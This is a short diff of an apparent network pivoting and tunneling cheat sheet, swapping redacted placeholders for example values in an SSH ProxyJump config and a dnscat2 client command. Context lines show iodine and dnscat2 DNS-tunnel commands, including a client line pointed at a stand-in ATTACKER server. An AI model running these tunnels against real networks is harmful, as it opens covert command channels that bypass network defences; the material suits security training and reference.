@@ -77,7 +77,7 @@ ssh -J jump1,jump2 user@TARGET
 Host internal-target
     HostName 10.10.10.100
     User admin
-    ProxyJump <EMAIL-REDACTED>
+    ProxyJump user@jumphost.example.com
 ```
 
 ---
@@ -245,7 +245,7 @@ iodine -f -P password t1.yourdomain.com
 # Server:
 ruby dnscat2.rb yourdomain.com
 # Client:
-./dnscat --dns=server=ATTACKER,port=53 --secret=<REDACTED>
+./dnscat --dns=server=ATTACKER,port=53 --secret=SHARED_SECRET
 ```
 
 ---
